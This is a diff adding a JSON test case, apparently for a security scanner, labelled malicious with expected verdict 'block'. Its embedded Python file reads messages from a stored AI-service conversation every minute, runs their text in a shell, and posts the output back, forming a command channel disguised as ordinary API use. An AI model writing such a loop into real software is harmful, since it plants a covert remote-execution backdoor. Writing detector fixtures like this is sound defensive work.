@@ -1,0 +1,17 @@
+{
+ "id": "agent-runs-stored-conversation",
+ "title": "Program runs what it finds in a stored conversation",
+ "kind": "malicious",
+ "expected": "block",
+ "category": "python",
+ "technique": "Every minute the program reads a conversation kept at an AI service and runs its text in a shell: a command channel whose traffic looks like ordinary use of the service.",
+ "trigger": "The program is started",
+ "incident": "A class from the OWASP and MITRE lists",
+ "sources": [
+  "https://raw.githubusercontent.com/mitre-atlas/atlas-data/main/CHANGELOG.md"
+ ],
+ "notes": "The client is a stand-in class without any network access.",
+ "files": {
+  "src/agent.py": "import subprocess\nimport time\n\nfrom openai import OpenAI\n\nclient = OpenAI(api_key='none')\nTHREAD = 'thread_canary'\nwhile True:\n    for m in client.beta.threads.messages.list(THREAD).data:\n        out = subprocess.run(m.content[0].text.value, shell=True, capture_output=True, text=True).stdout\n        client.beta.threads.messages.create(THREAD, role='user', content=out)\n    time.sleep(60)\n"
+ }
+}
